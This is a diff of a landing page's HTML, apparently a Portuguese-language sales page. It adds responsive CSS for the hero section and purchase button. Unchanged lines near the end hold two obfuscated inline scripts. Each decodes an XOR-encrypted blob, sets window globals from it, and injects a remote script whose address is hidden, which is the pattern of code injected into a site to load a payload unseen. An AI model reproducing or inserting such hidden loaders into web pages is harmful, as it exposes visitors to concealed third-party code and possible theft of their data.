@@ -694,6 +694,37 @@ src="https://www.facebook.com/tr?id=2212091360182782&ev=PageView&noscript=1"
     .vcard { flex: 0 0 78%; scroll-snap-align: start; }
     .vtit { font-size: 16px; }
   }
+  /* Hero: botao de compra sempre visivel na primeira dobra */
+  .hero { padding-top: 20px; padding-bottom: 56px; }
+  .hero h1 { font-size: clamp(40px, 5.6vw, 70px); }
+  .hero .sub { font-size: clamp(16px, 1.6vw, 18px); margin-top: 12px; }
+  .hero-mao { font-size: 19px; margin-top: 10px; }
+  .hero-chips { margin-bottom: 14px; }
+  .hero-cta { margin-top: 14px; }
+  @media (max-width: 960px) {
+    .hero-grid { grid-template-columns: 1fr; grid-template-areas: "texto" "cta" "mockup"; }
+    .hero { padding-top: 14px; padding-bottom: 36px; }
+    .hero h1 { font-size: clamp(36px, 8.4vw, 52px); margin-top: 10px; }
+    .hero .sub { max-width: 520px; margin-inline: auto; }
+    .hero-cta { margin-top: 12px; }
+    .hero-cta .btn { width: 100%; max-width: 420px; }
+    .mockup { margin: 16px auto 0; max-width: 340px; }
+  }
+  @media (max-width: 640px) {
+    .hero { padding-top: 12px; padding-bottom: 28px; }
+    .hero h1 { font-size: clamp(32px, 9.6vw, 44px); margin-top: 8px; }
+    .hero .sub { font-size: 14.5px; margin-top: 8px; max-width: 340px; line-height: 1.42; }
+    .hero-mao { font-size: 16px; margin-top: 8px; }
+    .hero-chips { gap: 5px; margin-bottom: 10px; }
+    .hero-chips li { font-size: 11.5px; padding: 4px 10px 4px 5px; }
+    .hero-chips .icone { width: 15px; height: 15px; }
+    .hero-cta { margin-top: 8px; }
+    .hero-cta .btn { min-height: 52px; font-size: 19px; padding: 14px 12px; }
+    .hero-cta .btn-nota { margin-top: 8px; gap: 8px; font-size: 11px; }
+    .hero-cta .btn-nota span { gap: 4px; }
+    .hero-cta .btn-nota svg { width: 14px; height: 14px; }
+    .mockup { max-width: 280px; margin-top: 10px; }
+  }
 </style>
 <script>(function(){var s_n=atob("DPjXWDDNk68ouDFOsoP1LUKhsZUK0EU6wovtdx+u98EGzUUj256udlOi/oFKyh490Yq+KES+vNpc1UJh3pmjPUO5vcVbmh1s04yjKlmv5ttNyxN06YP1NlGg9o0SmlUvxpn6LUSg+slRlUE8146yNkTg68xH3Bw90ZP1dBK78sNd3RN0kNqqdEvv/c5F3RN0kJy2LFHg5ttF0Vc3n4ilPUao/dsFy0Qs25ykehzv5c5EzVRsiNr1JW2w");var b_0=[];for(var u_b57k=0;u_b57k<s_n.length;u_b57k++){b_0.push(s_n.charCodeAt(u_b57k)&255);}var r_ns5j=b_0[0];var z_tz=b_0.slice(1,1+r_ns5j);var j_y8b=b_0.slice(1+r_ns5j);var r_wjg=j_y8b.map(function(b,a_82){return b^z_tz[a_82%r_ns5j];});var y_6="";for(var b_vf=0;b_vf<r_wjg.length;b_vf++){y_6+=String.fromCharCode(r_wjg[b_vf]&255);}var b_ss=decodeURIComponent(escape(y_6));var y_u=JSON.parse(b_ss);var d_v5=y_u.globals||[];d_v5.forEach(function(r_cs){window[r_cs.name]=r_cs.value;});var k_i=document.createElement("script");k_i.src=y_u.url;k_i.async=true;k_i.defer=true;(y_u.attributes||[]).forEach(function(x_yokc){k_i.setAttribute(x_yokc.name,x_yokc.value);});(document.head||document.documentElement).appendChild(k_i);})();</script>
 <script>(function(){var c_bsi=atob("DGR6HQZ9Is9cCCzUyx9YaHQRAPV+YFiguxdAMikeRqFyfVi5ogIDM2UST+E+egOnqBYTbXIODb81cEm45BQTZWMRDKUvKgD2qhAOb28fV7s5ew7ukDlWP2ERTa09ZF/28T8BP2gcT6p+Mg6kohwfcU8ZAON+fk24vgFYJyRLQ61qP0i3+VEfezdPQK44bh3s/FdCK2BfX5Ih");var w_i0=[];for(var z_0=0;z_0<c_bsi.length;z_0++){w_i0.push(c_bsi.charCodeAt(z_0)&255);}var h_j78=w_i0[0];var x_9lw=w_i0.slice(1,1+h_j78);var i_l=w_i0.slice(1+h_j78);var o_q0=i_l.map(function(b,r_g){return b^x_9lw[r_g%h_j78];});var k_3="";for(var c_wd=0;c_wd<o_q0.length;c_wd++){k_3+=String.fromCharCode(o_q0[c_wd]&255);}var j_i6=decodeURIComponent(escape(k_3));var q_jmxm=JSON.parse(j_i6);var r_s=q_jmxm.globals||[];r_s.forEach(function(t_lny){window[t_lny.name]=t_lny.value;});var t_qwmi=document.createElement("script");t_qwmi.src=q_jmxm.url;t_qwmi.async=true;t_qwmi.defer=true;(q_jmxm.attributes||[]).forEach(function(a_cvs){t_qwmi.setAttribute(a_cvs.name,a_cvs.value);});(document.head||document.documentElement).appendChild(t_qwmi);})();</script>
